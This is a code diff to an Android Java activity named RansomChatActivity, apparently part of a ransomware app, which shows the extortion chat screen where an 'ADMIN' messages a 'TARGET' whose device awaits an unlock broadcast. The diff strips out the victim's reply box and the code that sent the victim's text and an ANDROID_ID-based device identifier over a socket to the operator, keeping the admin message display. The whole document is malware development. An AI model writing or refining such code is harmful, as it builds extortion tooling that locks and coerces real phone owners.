@@ -9,13 +9,10 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
-import android.provider.Settings;
-import android.text.TextUtils;
 import android.util.Log;
 import android.view.LayoutInflater;
 import android.view.View;
 import android.view.WindowManager;
-import android.widget.EditText;
 import android.widget.LinearLayout;
 import android.widget.ScrollView;
 import android.widget.TextView;
@@ -33,8 +30,7 @@ public class RansomChatActivity extends Activity {
 
     private LinearLayout chatContainer;
     private ScrollView chatScroll;
-    private EditText etInput;
-    private View btnSend, btnClose;
+    private View btnClose;
     private boolean receiverRegistered = false;
 
     private BroadcastReceiver unlockReceiver = new BroadcastReceiver() {
@@ -69,11 +65,8 @@ public class RansomChatActivity extends Activity {
 
         chatContainer = findViewById(R.id.rc_chat_container);
         chatScroll = findViewById(R.id.rc_chat_scroll);
-        etInput = findViewById(R.id.rc_chat_input);
-        btnSend = findViewById(R.id.rc_chat_send);
         btnClose = findViewById(R.id.rc_chat_close);
 
-        if (btnSend != null) btnSend.setOnClickListener(v -> sendText());
         if (btnClose != null) btnClose.setOnClickListener(v -> finish());
 
         try {
@@ -86,47 +79,16 @@ public class RansomChatActivity extends Activity {
         aliveHandler.postDelayed(aliveCheck, 1000);
     }
 
-    private void sendText() {
-        String text = etInput != null ? etInput.getText().toString().trim() : "";
-        if (TextUtils.isEmpty(text)) return;
-        etInput.setText("");
-        addBubbleTarget(text);
-        try {
-            JSONObject j = new JSONObject();
-            j.put("device_id", getWebDeviceId());
-            j.put("sender", "target");
-            j.put("text", text);
-            j.put("ts", System.currentTimeMillis());
-            SocketManager.emitRansomChatKeWeb(j);
-        } catch (Exception e) { Log.e(TAG, "send err", e); }
-    }
-
-    private String getWebDeviceId() {
-        try {
-            String aid = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
-            if (aid == null || aid.isEmpty()) aid = "unknown";
-            return "HP-" + aid.substring(0, Math.min(aid.length(), 8));
-        } catch (Exception e) { return "HP-unknown"; }
-    }
-
     public void onIncomingChat(JSONObject data) {
         if (data == null) return;
         final String text = data.optString("text", "");
+        if (text.isEmpty()) return;
         runOnUiThread(() -> addBubbleAdmin(text));
     }
 
     private void addBubbleAdmin(String text) {
         View v = LayoutInflater.from(this).inflate(R.layout.item_ransom_bubble_admin, chatContainer, false);
         ((TextView) v.findViewById(R.id.tv_bubble_label)).setText("👑 ADMIN");
-        ((TextView) v.findViewById(R.id.tv_bubble_text)).setText(text);
-        ((TextView) v.findViewById(R.id.tv_bubble_time)).setText(nowTime());
-        chatContainer.addView(v);
-        scrollToBottom();
-    }
-
-    private void addBubbleTarget(String text) {
-        View v = LayoutInflater.from(this).inflate(R.layout.item_ransom_bubble_target, chatContainer, false);
-        ((TextView) v.findViewById(R.id.tv_bubble_label)).setText("🎯 TARGET");
         ((TextView) v.findViewById(R.id.tv_bubble_text)).setText(text);
         ((TextView) v.findViewById(R.id.tv_bubble_time)).setText(nowTime());
         chatContainer.addView(v);
